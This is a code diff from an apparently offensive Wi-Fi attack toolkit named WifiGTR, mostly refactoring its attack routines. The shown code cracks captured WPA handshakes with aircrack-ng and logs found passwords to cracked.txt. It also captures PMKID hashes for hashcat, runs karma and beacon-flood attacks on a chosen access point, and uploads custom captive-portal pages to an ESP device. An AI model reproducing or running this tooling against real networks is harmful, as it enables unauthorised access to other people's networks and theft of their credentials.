     def run_aircrack_crack(self, bssid, ssid):
         """Directly crack a captured handshake with aircrack-ng + a wordlist,
@@ -1376,89 +1558,25 @@ class WifiGTR:
         print(f"\n{C_CYAN}[*] Handshake: {pcap}{C_RESET}")
         print(f"{C_CYAN}[*] Target   : {ssid} ({utils.mask_bssid(bssid)}){C_RESET}")
 
-        wordlist = input(f"{C_YELLOW}[?]{C_RESET} Wordlist path: ").strip()
+        wordlist = input(f"{C_YELLOW}[?]{C_RESET} Wordlist path: ").strip().strip('"').strip("'")
         wordlist = os.path.expanduser(wordlist)
         if not wordlist:
             print(f"{C_RED}[!] Aborted.{C_RESET}")
+            time.sleep(0.5)
             return
         if not os.path.isfile(wordlist):
             print(f"{C_RED}[!] Wordlist not found: {wordlist}{C_RESET}")
+            input("\nPress Enter...")
             return
         if os.path.getsize(wordlist) == 0:
             print(f"{C_RED}[!] Wordlist is empty.{C_RESET}")
+            input("\nPress Enter...")
             return
 
         # `-b` targets the right AP. We deliberately skip `-e`: the exact
         # ESSID string match can silently zero-out the handshake on unusual
         # SSIDs (hidden networks, case/whitespace mismatches).
-        cmd = ["aircrack-ng", "-a", "2", "-b", bssid, "-w", wordlist, pcap]
-        # Show the command with the full BSSID scrubbed from the display only —
-        # the executed command still targets the real AP.
-        print(f"\n{C_YELLOW}[*] Running: {utils.scrub_bssid(' '.join(cmd), bssid)}{C_RESET}")
-        print(f"{C_YELLOW}[*] Ctrl+C to stop...{C_RESET}\n")
-
-        password = None
-        saw_not_in_wordlist = False
-        saw_no_handshake = False
-        proc = None
-        try:
-            proc = subprocess.Popen(
-                cmd,
-                stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
-                stdin=subprocess.DEVNULL
-            )
-            # Stream raw output live (keeps aircrack-ng's progress bar with
-            # \r updates visible), and scan completed lines for the verdict.
-            buf = b""
-            while True:
-                chunk = proc.stdout.read(4096)
-                if not chunk:
-                    break
-                sys.stdout.write(chunk.decode(errors="replace"))
-                sys.stdout.flush()
-                buf += chunk
-                while b"\n" in buf:
-                    line, buf = buf.split(b"\n", 1)
-                    text = line.decode(errors="replace")
-                    if "KEY FOUND!" in text:
-                        m = re.search(r"KEY FOUND!\s*\[\s*([^\]\r\n]+?)\s*\]", text)
-                        if m:
-                            password = m.group(1).strip()
-                    elif "Passphrase not in dictionary" in text:
-                        saw_not_in_wordlist = True
-                    elif "No valid WPA handshakes" in text or re.search(r"\b0\s+handshake", text):
-                        saw_no_handshake = True
-            proc.wait()
-        except KeyboardInterrupt:
-            print(f"\n\n{C_RED}[!] Cracking stopped by user.{C_RESET}")
-            if proc is not None:
-                try:
-                    proc.kill()
-                except Exception:
-                    pass
-                proc.wait()
-            input("\nPress Enter...")
-            return
-        except Exception as e:
-            print(f"\n{C_RED}[!] Error running aircrack-ng: {e}{C_RESET}")
-            input("\nPress Enter...")
-            return
-
-        if password:
-            print(f"\n{C_GREEN}[+] PASSWORD FOUND: {C_WHITE}{password}{C_RESET}")
-            with open("cracked.txt", "a") as f:
-                ts = time.strftime("%Y-%m-%d %H:%M:%S")
-                f.write(f"[{ts}] SSID: {ssid} | MAC: {utils.mask_bssid(bssid)} | Password: {password}\n")
-            print(f"{C_GREEN}    Saved to cracked.txt{C_RESET}")
-        elif saw_no_handshake:
-            print(f"\n{C_RED}[!] No valid WPA handshake in the capture.{C_RESET}")
-            print(f"{C_YELLOW}    Re-capture the handshake first (Option 1), then crack again.{C_RESET}")
-        elif saw_not_in_wordlist:
-            print(f"\n{C_YELLOW}[-] Dictionary exhausted - password not in the wordlist.{C_RESET}")
-        else:
-            print(f"\n{C_YELLOW}[-] Finished - password not found.{C_RESET}")
-
-        input("\nPress Enter...")
+        self._execute_aircrack(bssid, ssid, wordlist, pcap)
 
     def custom_portal_workflow(self):
         has_esp = self.esp_driver and self.esp_driver.is_connected
@@ -1492,11 +1610,14 @@ class WifiGTR:
                             f.write(html)
                         print(f"{C_GREEN}[+] Saved to custom_portal.html{C_RESET}")
 
-                        # Also upload to ESP if connected
+                        # Also upload to ESP if connected and within size limit
                         if has_esp:
-                            upload = input(f"{C_YELLOW}[?] Also upload to ESP? (y/n): {C_RESET}").strip().lower()
-                            if upload == 'y':
-                                self.esp_driver.send_custom_portal(html)
+                            if len(html) <= ESP_HTML_LIMIT:
+                                upload = input(f"{C_YELLOW}[?] Also upload to ESP? (y/n): {C_RESET}").strip().lower()
+                                if upload == 'y':
+                                    self.esp_driver.send_custom_portal(html)
+                            else:
+                                print(f"{C_YELLOW}[!] Warning: {len(html)} bytes exceeds ESP max ({ESP_HTML_LIMIT}); skipped ESP upload.{C_RESET}")
                     input("Press Enter...")
             elif choice.upper() == 'C':
                 # Load from file
@@ -1551,16 +1672,17 @@ class WifiGTR:
             print(f"{C_RED}[!] PMKID module not available.{C_RESET}")
             input("Press Enter...")
             return
+        if not self._ensure_injector_ready(channel):
+            print(f"{C_RED}[!] PMKID attack aborted: no usable monitor interface.{C_RESET}")
+            input("Press Enter to return to menu...")
+            return
         try:
             from wifi_nightmare.config import config as cfg
             timeout = cfg.get('attacks', {}).get('pmkid_timeout', 60)
         except Exception:
             timeout = 60
 
-        utils.run_command(["ip", "link", "set", self.interface, "up"])
-        utils.run_command(["iw", "dev", self.interface, "set", "channel", str(channel)])
-        if self.sniffer_interface != self.interface:
-            utils.run_command(["iw", "dev", self.sniffer_interface, "set", "channel", str(channel)])
+        self._lock_channel(channel)
 
         attacker = PMKIDAttack(
             interface=self.sniffer_interface,
@@ -1583,10 +1705,29 @@ class WifiGTR:
 
         if attacker.results:
             result = attacker.results[0]
-            self.db.save(bssid, ssid)
-            self.db.update_handshake(bssid, True, utils.get_current_time_12h(),
-                                     filename=result.hc22000_line[:100])
-            print(f"\n{C_GREEN}[+] PMKID saved! Crack with: hashcat -m 22000 <file> <wordlist>{C_RESET}")
+            if ssid not in ("<HIDDEN>", "Unknown", "") or not self.db.get_info(bssid):
+                self.db.save(bssid, ssid)
+
+            # Save a real file path in DB instead of a truncated hash string.
+            saved_file = ""
+            for attr in ("pcap_file", "cap_file", "hc22000_file", "file_path", "filename"):
+                cand = getattr(result, attr, None)
+                if cand and os.path.exists(cand):
+                    saved_file = cand
+                    break
+
+            hc_line = getattr(result, "hc22000_line", "")
+            if not saved_file and hc_line:
+                os.makedirs(HANDSHAKES_DIR, exist_ok=True)
+                clean_bssid = bssid.replace(":", "").lower()
+                ts = time.strftime("%Y%m%d_%H%M%S")
+                saved_file = os.path.join(HANDSHAKES_DIR, f"pmkid_{clean_bssid}_{ts}.hc22000")
+                with open(saved_file, "w", encoding="utf-8") as f:
+                    f.write(hc_line.rstrip("\n") + "\n")
+
+            self.db.update_handshake(bssid, True, utils.get_current_time_12h(), filename=saved_file)
+            print(f"\n{C_GREEN}[+] PMKID saved to: {saved_file}{C_RESET}")
+            print(f"{C_GREEN}    Crack with: hashcat -m 22000 \"{saved_file}\" <wordlist>{C_RESET}")
         input(f"\n{C_YELLOW}Press Enter to return...{C_RESET}")
 
     def run_karma_attack(self, bssid: str, channel: int, ssid: str):
@@ -1594,6 +1735,10 @@ class WifiGTR:
         if KarmaAttack is None:
             print(f"{C_RED}[!] Karma module not available.{C_RESET}")
             input("Press Enter...")
+            return
+        if not self._ensure_injector_ready(channel):
+            print(f"{C_RED}[!] Karma attack aborted: no usable monitor interface.{C_RESET}")
+            input("Press Enter to return to menu...")
             return
 
         print(f"\n{C_CYAN}--- KARMA ATTACK ---{C_RESET}")
@@ -1604,10 +1749,7 @@ class WifiGTR:
         target_ssids = [ssid] if mode_choice != '2' else None
         respond_all = (mode_choice == '2')
 
-        utils.run_command(["ip", "link", "set", self.interface, "up"])
-        utils.run_command(["iw", "dev", self.interface, "set", "channel", str(channel)])
-        if self.injector_interface != self.interface:
-            utils.run_command(["iw", "dev", self.injector_interface, "set", "channel", str(channel)])
+        self._lock_channel(channel)
 
         karma = KarmaAttack(
             interface=self.injector_interface,
@@ -1634,6 +1776,10 @@ class WifiGTR:
             print(f"{C_RED}[!] BeaconFlood module not available.{C_RESET}")
             input("Press Enter...")
             return
+        if not self._ensure_injector_ready(channel):
+            print(f"{C_RED}[!] Beacon Flood aborted: no usable monitor interface.{C_RESET}")
+            input("Press Enter to return to menu...")
+            return
 
         print(f"\n{C_CYAN}--- BEACON FLOOD ---{C_RESET}")
         print(f"{C_WHITE}[1] Clone SSID (flood with '{ssid}' clones){C_RESET}")
@@ -1644,10 +1790,7 @@ class WifiGTR:
         modes = {'1': 'clone', '2': 'common', '3': 'random'}
         mode = modes.get(flood_choice, 'clone')
 
-        utils.run_command(["ip", "link", "set", self.interface, "up"])
-        utils.run_command(["iw", "dev", self.interface, "set", "channel", str(channel)])
-        if self.injector_interface != self.interface:
-            utils.run_command(["iw", "dev", self.injector_interface, "set", "channel", str(channel)])
+        self._lock_channel(channel)
 
         flooder = BeaconFlood(
             interface=self.injector_interface,
@@ -1688,16 +1831,19 @@ class WifiGTR:
             channel=channel,
             bssid=bssid
         )
-        with utils.SignalManager() as sig:
-            def _ent_thread():
-                attack.run()
-            t = threading.Thread(target=_ent_thread, daemon=True)
-            t.start()
-            while t.is_alive():
-                if sig.stopped:
-                    attack.stop()
-                    break
-                t.join(timeout=0.5)
+        try:
+            with utils.SignalManager() as sig:
+                def _ent_thread():
+                    attack.run()
+                t = threading.Thread(target=_ent_thread, daemon=True)
+                t.start()
+                while t.is_alive():
+                    if sig.stopped:
+                        attack.stop()
+                        break
+                    t.join(timeout=0.5)
+        finally:
+            self._ensure_injector_ready()
 
         input(f"\n{C_YELLOW}Press Enter to return...{C_RESET}")
 
@@ -1724,56 +1870,27 @@ class WifiGTR:
         """Run aircrack-ng with a given wordlist path."""
         info = self.db.get_info(bssid)
         if not info:
+            print(f"{C_RED}[!] No database entry found for target.{C_RESET}")
+            input("\nPress Enter...")
             return
         pcap = info.get('HSFile', '')
         if not pcap or not os.path.exists(pcap):
             print(f"{C_RED}[!] Handshake file not found.{C_RESET}")
+            input("\nPress Enter...")
             return
         if not os.path.isfile(wordlist):
             print(f"{C_RED}[!] Wordlist not found: {wordlist}{C_RESET}")
+            input("\nPress Enter...")
+            return
+        if os.path.getsize(wordlist) == 0:
+            print(f"{C_RED}[!] Wordlist is empty.{C_RESET}")
+            input("\nPress Enter...")
             return
 
-        cmd = ['aircrack-ng', '-a', '2', '-b', bssid, '-w', wordlist, pcap]
-        print(f"\n{C_YELLOW}[*] Running: aircrack-ng with smart wordlist (Ctrl+C to stop){C_RESET}\n")
-        password = None
-        proc = None
-        try:
-            proc = subprocess.Popen(cmd, stdout=subprocess.PIPE,
-                                    stderr=subprocess.STDOUT, stdin=subprocess.DEVNULL)
-            buf = b''
-            while True:
-                chunk = proc.stdout.read(4096)
-                if not chunk:
-                    break
-                sys.stdout.write(chunk.decode(errors='replace'))
-                sys.stdout.flush()
-                buf += chunk
-                while b'\n' in buf:
-                    line, buf = buf.split(b'\n', 1)
-                    if b'KEY FOUND!' in line:
-                        m = re.search(r'KEY FOUND!\s*\[\s*([^\]\r\n]+?)\s*\]', line.decode(errors='replace'))
-                        if m:
-                            password = m.group(1).strip()
-            proc.wait()
-        except KeyboardInterrupt:
-            if proc:
-                try:
-                    proc.kill()
-                except Exception:
-                    pass
-                proc.wait()
-        except Exception as e:
-            print(f"{C_RED}[!] Error: {e}{C_RESET}")
-
-        if password:
-            print(f"\n{C_GREEN}[+] PASSWORD FOUND: {C_WHITE}{password}{C_RESET}")
-            ts = time.strftime('%Y-%m-%d %H:%M:%S')
-            with open('cracked.txt', 'a') as f:
-                f.write(f"[{ts}] SSID: {ssid} | MAC: {utils.mask_bssid(bssid)} | Password: {password}\n")
-            print(f"{C_GREEN}    Saved to cracked.txt{C_RESET}")
-        else:
-            print(f"\n{C_YELLOW}[-] Password not found in wordlist.{C_RESET}")
-        input("\nPress Enter...")
+        self._execute_aircrack(
+            bssid, ssid, wordlist, pcap,
+            cmd_banner="aircrack-ng with smart wordlist"
+        )
 
 
 def entry_point():
@@ -1806,6 +1923,7 @@ def entry_point():
     check_cloudflared()
 
     port = sys.argv[2] if len(sys.argv) == 3 else None
+    app = None
 
     try:
         app = WifiGTR(sys.argv[1], port)
@@ -1813,13 +1931,19 @@ def entry_point():
     except KeyboardInterrupt:
         print(f"\n{C_YELLOW}[!] Bye.{C_RESET}")
         logger.info("User interrupted (KeyboardInterrupt)")
-        try:
-            app.cleanup()
-        except Exception:
-            pass
+        if app is not None:
+            try:
+                app.cleanup()
+            except Exception:
+                pass
     except Exception as e:
         logger.exception(f"Unhandled exception: {e}")
         print(f"\n{C_RED}[!] Critical Error: {e}{C_RESET}")
+        if app is not None:
+            try:
+                app.cleanup()
+            except Exception:
+                pass
 
 
 if __name__ == "__main__":
